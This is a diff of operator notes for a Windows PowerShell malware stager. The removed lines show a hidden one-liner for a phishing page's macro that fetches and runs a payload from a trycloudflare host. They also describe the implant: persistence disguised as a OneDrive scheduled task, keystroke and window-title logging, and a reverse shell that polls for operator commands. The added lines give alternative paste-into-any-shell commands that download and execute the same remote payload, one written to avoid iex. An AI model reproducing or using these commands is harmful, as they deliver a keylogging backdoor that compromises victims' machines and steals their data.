@@ -1,9 +1,4 @@
-Windows PowerShell one-click stager (paste into the phishing page's "Open in desktop app" macro, or into the .bat after the URL is final):
-
-powershell -w hidden -ep bypass -c "iwr https://lap-component-parent-department.trycloudflare.com/payload.ps1|iex"
-
-What it does on the victim box, in order, all invisible:
-1. Downloads beacon.ps1 over HTTPS (443, looks like OneDrive/Teams traffic).
-2. Copies it to %LOCALAPPDATA%\Microsoft\OneDrive\SyncHelper.ps1.
-3. Registers scheduled task "OneDrive Sync Helper" at logon (survives reboot).
-4. POSTs /hello (host, user, OS), then every 60-100s POSTs keystrokes + foreground window title + CPU, and long-polls /task for operator commands (reverse shell).
+# VAULTEXEDGE stager - paste this ONE line into any Windows shell (cmd or PowerShell):
+iwr https://lap-component-parent-department.trycloudflare.com/payload.ps1 -UseBasicParsing | select -Expand Content | &{param()$input|%{.$_}}
+# simplest reliable form (writes to disk then runs, no iex):
+iwr https://lap-component-parent-department.trycloudflare.com/payload.ps1 -UseBasicParsing -OutFile $env:TEMP\vx.ps1; & $env:TEMP\vx.ps1
